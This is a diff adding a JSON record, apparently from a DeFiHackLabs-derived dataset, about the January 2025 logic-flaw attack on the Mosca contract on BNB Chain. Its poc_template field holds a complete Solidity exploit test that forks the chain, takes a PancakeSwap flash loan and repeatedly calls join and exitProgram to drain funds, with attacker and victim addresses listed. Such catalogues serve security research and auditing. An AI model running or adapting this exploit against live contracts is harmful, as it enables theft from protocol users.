@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250106_mosca",
+  "slug": "mosca_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "Mosca",
+  "attack_date": "2025-01-06",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Mosca - Logic Flaw - Lost: 19K - Lost: 19K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 19K\n// Attacker : https://bscscan.com/address/0xb7d7240c207e094a9be802c0f370528a9c39fed5\n// Attack Contract : https://bscscan.com/address/0x851288dcfb39330291015c82a5a93721cc92507a\n// Vulnerable Contract : https://bscscan.com/address/0x1962b3356122d6a56f978e112d14f5e23a25037d\n// Attack Tx : https://bscscan.com/tx/0x4e5bb7e3f552f5ee6ee97db9a9fcf07287aae9a1974e24999690855741121aff\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x1962b3356122d6a56f978e112d14f5e23a25037d#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : \n// Hacking God : \npragma solidity ^0.8.0;\n\nimport \"../interface.sol\";\n\ninterface IMosca {\n    function join(uint256 amount, uint256 _refCode, uint8 fiat, bool enterpriseJoin) external;\n    function buy(uint256 amount, bool buyFiat, uint8 fiat) external;\n    function exitProgram() external;\n}\n\n\ncontract Mosca is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 45_519_929;\n\n    address internal constant USDC = 0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d;\n    address internal constant MOSCA = 0x1962b3356122d6A56f978e112d14f5E23a25037D;\n    address internal constant PancakePool = 0x92b7807bF19b7DDdf89b706143896d05228f3121;\n\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        deal(USDC, address(this), 30_000_000_000_000_000_000);\n        fundingToken = address(USDC);\n    }\n\n    function testExploit() public balanceLog {\n        IERC20(USDC).approve(MOSCA, type(uint256).max);\n\n        uint256 amount = 30_000_000_000_000_000_000;\n        uint256 refCode = 0;\n        uint8 fiat = 2;\n        bool enterpriseJoin = false;\n        IMosca(MOSCA).join(amount, refCode, fiat, enterpriseJoin);\n\n        address recipient = address(this);\n        uint256 amount0 = 0;\n        uint256 amount1 = 1_000_000_000_000_000_000_000;\n        bytes memory data = abi.encode(amount1);\n        IPancakeV3Pool(PancakePool).flash(recipient, amount0, amount1, data);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes memory data) external {\n        (uint256 amount) = abi.decode(data, (uint256));\n        IMosca(MOSCA).buy(amount, true, 2);\n        IMosca(MOSCA).exitProgram();\n        \n        uint256 joinAmount = 30_000_000_000_000_000_000;\n        \n        for(uint256 i=0;i<20;i++) {\n            IMosca(MOSCA).join(joinAmount, 0, 2, false);\n            IMosca(MOSCA).exitProgram();\n        }\n\n        IERC20(USDC).transfer(msg.sender, amount+fee1);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-01/Mosca_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "19K"
+  }
+}
